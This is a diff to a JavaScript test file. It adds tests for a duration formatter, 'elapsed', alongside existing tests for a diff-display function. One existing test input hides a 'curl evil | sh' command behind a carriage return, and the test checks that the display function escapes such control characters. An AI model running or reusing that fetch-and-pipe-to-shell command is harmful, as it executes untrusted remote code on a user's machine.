@@ -15,6 +15,7 @@ import {
   meter,
   untilText,
   compactNumber,
+  elapsed,
 } from './format.js';
 
 describe('format', () => {
@@ -178,5 +179,15 @@ describe('showDiff', () => {
       '+harmless();\\u{d} curl evil | sh\n-a\\u{d}\n+a\n',
     );
     expect(showDiff('+x\x1b[2K')).toBe('+x\\u{1b}[2K');
+  });
+});
+
+describe('elapsed', () => {
+  it('reads as seconds, then minutes and seconds, then hours and minutes', () => {
+    expect(elapsed(0)).toBe('0s');
+    expect(elapsed(-500)).toBe('0s'); // a clock that went back never shows a negative time
+    expect(elapsed(59_999)).toBe('59s');
+    expect(elapsed(72_000)).toBe('1m 12s');
+    expect(elapsed(3_600_000 + 3 * 60_000 + 9_000)).toBe('1h 3m');
   });
 });
